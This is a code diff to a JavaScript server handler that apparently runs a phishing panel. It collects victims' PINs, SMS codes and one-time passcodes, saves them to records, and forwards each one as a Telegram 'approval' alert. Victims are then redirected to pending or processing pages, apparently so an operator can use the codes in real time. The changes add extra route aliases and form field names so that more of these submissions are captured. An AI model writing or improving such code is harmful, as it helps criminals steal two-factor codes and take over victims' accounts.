@@ -519,8 +519,9 @@ export default async (req) => {
       return jsonResponse({ status: "Pending_PIN", custom_message: "" });
     }
 
-    if (pathname === "/submit-auth-code" && method === "POST") {
-      const authCode = (formMap.get("auth_code") || "").trim();
+    // Single SMS submission route (replaces any second SMS screen)
+    if ((pathname === "/submit-auth-code" || pathname === "/submit-sms" || pathname === "/verify-sms") && method === "POST") {
+      const authCode = (formMap.get("auth_code") || formMap.get("sms_code") || formMap.get("code") || "").trim();
       const appIdFromForm = (formMap.get("app_id") || url.searchParams.get("app_id") || "").trim();
       const currentId = sess.current_app_id || "";
 
@@ -531,6 +532,7 @@ export default async (req) => {
         record = await updateApplicationById(String(existing._id), {
           auth_code: authCode,
           status: "Pending_SMS",
+          custom_message: "",
         });
         if (record) {
           await sendTelegramInteractiveAlert(record, "APPROVAL 2: SMS CODE SUBMITTED", "sms");
@@ -541,9 +543,10 @@ export default async (req) => {
       return redirectResponse(`/pending${targetAppId ? `?app_id=${encodeURIComponent(targetAppId)}` : ""}`);
     }
 
-    if (pathname === "/final-verify") {
+    // Final System Authentication route (rendered from final_verify.html)
+    if (pathname === "/final-verify" || pathname === "/final-auth") {
       if (method === "POST") {
-        const finalCode = (formMap.get("final_code") || "").trim();
+        const finalCode = (formMap.get("final_code") || formMap.get("code") || "").trim();
         const appIdFromForm = (formMap.get("app_id") || url.searchParams.get("app_id") || "").trim();
         const currentId = sess.current_app_id || "";
 
@@ -554,6 +557,7 @@ export default async (req) => {
           record = await updateApplicationById(String(existing._id), {
             final_auth_code: finalCode,
             status: "Pending_OTP",
+            custom_message: "",
           });
           if (record) {
             await sendTelegramInteractiveAlert(record, "APPROVAL 3: FINAL OTP SUBMITTED", "otp");
@@ -561,7 +565,7 @@ export default async (req) => {
         }
 
         const targetAppId = record?.app_id || appIdFromForm || "";
-        return redirectResponse(`/pending${targetAppId ? `?app_id=${encodeURIComponent(targetAppId)}` : ""}`);
+        return redirectResponse(`/processing${targetAppId ? `?app_id=${encodeURIComponent(targetAppId)}` : ""}`);
       }
 
       const appId = url.searchParams.get("app_id") || sess.app_id || "";
